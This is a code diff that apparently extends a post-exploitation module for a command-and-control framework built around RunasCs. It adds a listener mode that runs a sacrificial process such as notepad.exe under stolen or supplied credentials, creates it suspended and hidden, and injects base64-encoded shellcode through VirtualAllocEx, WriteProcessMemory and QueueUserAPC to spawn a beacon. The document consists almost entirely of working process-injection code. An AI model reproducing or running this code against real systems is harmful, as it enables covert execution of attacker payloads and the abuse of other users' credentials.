@@ -61,14 +61,54 @@ options:
     depends_on:
       - name: Credentials
         values: ['Manual']
+  - name: Mode
+    description: Run a command or spawn a beacon via a listener.
+    required: true
+    value: Command
+    strict: true
+    suggested_values:
+      - Command
+      - Listener
+  - name: Listener
+    description: Listener to spawn a beacon as the target user.
+    required: true
+    value: ''
+    depends_on:
+      - name: Mode
+        values: ['Listener']
+  - name: Language
+    description: Language of the stager to generate.
+    required: false
+    value: powershell
+    strict: true
+    suggested_values:
+      - powershell
+      - csharp
+      - ironpython
+    depends_on:
+      - name: Mode
+        values: ['Listener']
+  - name: ProcessName
+    description: Sacrificial process to spawn and inject into.
+    required: false
+    value: notepad.exe
+    depends_on:
+      - name: Mode
+        values: ['Listener']
   - name: Cmd
     description: Command to execute.
     required: true
     value: cmd.exe
+    depends_on:
+      - name: Mode
+        values: ['Command']
   - name: Arguments
     description: Optional arguments for the command.
     required: false
     value: ''
+    depends_on:
+      - name: Mode
+        values: ['Command']
   - name: ProcessFunction
     description: >-
       Force a specific CreateProcess variant (auto selects based on
@@ -114,15 +154,148 @@ csharp:
     using System;
     using System.IO;
     using System.Text;
+    using System.Runtime.InteropServices;
 
     public static class Program
     {
+        [DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+        static extern bool CreateProcessWithLogonW(
+            string lpUsername, string lpDomain, string lpPassword,
+            uint dwLogonFlags, string lpApplicationName, string lpCommandLine,
+            uint dwCreationFlags, IntPtr lpEnvironment,
+            string lpCurrentDirectory,
+            ref STARTUPINFO lpStartupInfo,
+            out PROCESS_INFORMATION lpProcessInformation);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern IntPtr VirtualAllocEx(
+            IntPtr hProcess, IntPtr lpAddress, uint dwSize,
+            uint flAllocationType, uint flProtect);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool WriteProcessMemory(
+            IntPtr hProcess, IntPtr lpBaseAddress, byte[] lpBuffer,
+            uint nSize, out IntPtr lpNumberOfBytesWritten);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern uint QueueUserAPC(
+            IntPtr pfnAPC, IntPtr hThread, IntPtr dwData);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern uint ResumeThread(IntPtr hThread);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool CloseHandle(IntPtr hObject);
+
+        [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+        struct STARTUPINFO
+        {
+            public int cb;
+            public string lpReserved, lpDesktop, lpTitle;
+            public int dwX, dwY, dwXSize, dwYSize;
+            public int dwXCountChars, dwYCountChars, dwFillAttribute;
+            public int dwFlags;
+            public short wShowWindow, cbReserved2;
+            public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+        }
+
+        [StructLayout(LayoutKind.Sequential)]
+        struct PROCESS_INFORMATION
+        {
+            public IntPtr hProcess, hThread;
+            public int dwProcessId, dwThreadId;
+        }
+
+        const uint CREATE_SUSPENDED = 0x00000004;
+        const uint CREATE_NO_WINDOW = 0x08000000;
+        const uint MEM_COMMIT = 0x1000;
+        const uint MEM_RESERVE = 0x2000;
+        const uint PAGE_EXECUTE_READ = 0x20;
+        const uint PAGE_READWRITE = 0x04;
+        const uint LOGON_WITH_PROFILE = 1;
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool VirtualProtectEx(
+            IntPtr hProcess, IntPtr lpAddress, uint dwSize,
+            uint flNewProtect, out uint lpflOldProtect);
+
         public static void Main(string[] args)
         {
             string[] decoded = new string[args.Length];
             for (int i = 0; i < args.Length; i++)
                 decoded[i] = Encoding.UTF8.GetString(Convert.FromBase64String(args[i]));
 
+            if (decoded.Length > 0 && decoded[0] == "--inject")
+                InjectMode(decoded);
+            else
+                CommandMode(decoded);
+        }
+
+        static void InjectMode(string[] args)
+        {
+            // args: --inject, username, password, domain, processName, shellcodeB64
+            string user = args[1];
+            string pass = args[2];
+            string dom = args.Length > 3 ? args[3] : "";
+            string proc = args.Length > 4 ? args[4] : "notepad.exe";
+            byte[] sc = Convert.FromBase64String(args[5]);
+
+            var si = new STARTUPINFO();
+            si.cb = Marshal.SizeOf(si);
+            PROCESS_INFORMATION pi;
+
+            bool ok = CreateProcessWithLogonW(
+                user, dom, pass, LOGON_WITH_PROFILE,
+                null, proc,
+                CREATE_SUSPENDED | CREATE_NO_WINDOW,
+                IntPtr.Zero, null, ref si, out pi);
+
+            if (!ok)
+            {
+                Console.WriteLine("[-] CreateProcessWithLogonW failed: " +
+                    Marshal.GetLastWin32Error());
+                return;
+            }
+
+            try
+            {
+                IntPtr addr = VirtualAllocEx(pi.hProcess, IntPtr.Zero,
+                    (uint)sc.Length, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+                if (addr == IntPtr.Zero)
+                {
+                    Console.WriteLine("[-] VirtualAllocEx failed: " +
+                        Marshal.GetLastWin32Error());
+                    return;
+                }
+
+                IntPtr written;
+                if (!WriteProcessMemory(pi.hProcess, addr, sc,
+                    (uint)sc.Length, out written))
+                {
+                    Console.WriteLine("[-] WriteProcessMemory failed: " +
+                        Marshal.GetLastWin32Error());
+                    return;
+                }
+
+                uint oldProtect;
+                VirtualProtectEx(pi.hProcess, addr, (uint)sc.Length,
+                    PAGE_EXECUTE_READ, out oldProtect);
+
+                QueueUserAPC(addr, pi.hThread, IntPtr.Zero);
+                ResumeThread(pi.hThread);
+
+                Console.WriteLine("[+] Injected " + sc.Length +
+                    " bytes into " + proc + " (PID " + pi.dwProcessId + ")");
+            }
+            finally
+            {
+                CloseHandle(pi.hThread);
+                CloseHandle(pi.hProcess);
+            }
+        }
+
+        static void CommandMode(string[] args)
+        {
             using (StringWriter sw = new StringWriter())
             {
                 TextWriter origOut = Console.Out;
@@ -131,7 +304,7 @@ csharp:
                 Console.SetError(sw);
                 try
                 {
-                    string result = RunasCsMainClass.RunasCsMain(decoded);
+                    string result = RunasCsMainClass.RunasCsMain(args);
                     sw.Write(result);
                 }
                 catch (Exception ex)
